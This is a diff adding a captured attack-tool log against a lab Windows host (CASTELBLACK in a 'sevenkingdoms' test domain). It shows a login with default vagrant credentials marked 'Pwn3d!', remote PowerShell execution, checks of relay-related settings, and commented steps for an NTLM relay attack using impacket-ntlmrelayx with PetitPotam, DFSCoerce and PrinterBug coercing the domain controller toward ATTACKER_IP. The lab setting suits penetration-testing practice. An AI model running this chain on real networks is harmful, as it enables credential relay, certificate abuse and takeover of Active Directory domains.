@@ -1,0 +1,17 @@
+WINRM                    192.168.56.22   5985   CASTELBLACK      [*] Windows 10 / Server 2019 Build 17763 (name:CASTELBLACK) (domain:north.sevenkingdoms.local) 
+WINRM                    192.168.56.22   5985   CASTELBLACK      [+] CASTELBLACK\vagrant:vagrant (Pwn3d!)
+WINRM                    192.168.56.22   5985   CASTELBLACK      [+] Executed command (shell type: powershell)
+WINRM                    192.168.56.22   5985   CASTELBLACK      SMB signing required:    False
+WINRM                    192.168.56.22   5985   CASTELBLACK      LDAPServerIntegrity:       (1=None, 2=Require)
+WINRM                    192.168.56.22   5985   CASTELBLACK      SuppressExtendedProtection:
+WINRM                    192.168.56.22   5985   CASTELBLACK      
+WINRM                    192.168.56.22   5985   CASTELBLACK      --- Coerce-vector services ---
+WINRM                    192.168.56.22   5985   CASTELBLACK      
+WINRM                    192.168.56.22   5985   CASTELBLACK      # 1) Start ntlmrelayx with the right target:
+WINRM                    192.168.56.22   5985   CASTELBLACK      #      impacket-ntlmrelayx -t ldap://<DC>      (mint cert / RBCD)
+WINRM                    192.168.56.22   5985   CASTELBLACK      #      impacket-ntlmrelayx -t http://<CA>/certsrv/certfnsh.asp -smb2support
+WINRM                    192.168.56.22   5985   CASTELBLACK      #      impacket-ntlmrelayx -t smb://<RELAY>    (if smb signing disabled there)
+WINRM                    192.168.56.22   5985   CASTELBLACK      # 2) Coerce DC auth back to ATTACKER_IP:
+WINRM                    192.168.56.22   5985   CASTELBLACK      #      petitpotam.py -u U -p P -d D ATTACKER_IP DC_IP
+WINRM                    192.168.56.22   5985   CASTELBLACK      #      dfscoerce.py  ATTACKER_IP DC_IP -u U -p P -d D
+WINRM                    192.168.56.22   5985   CASTELBLACK      #      printerbug.py D/U:P@DC ATTACKER_IP
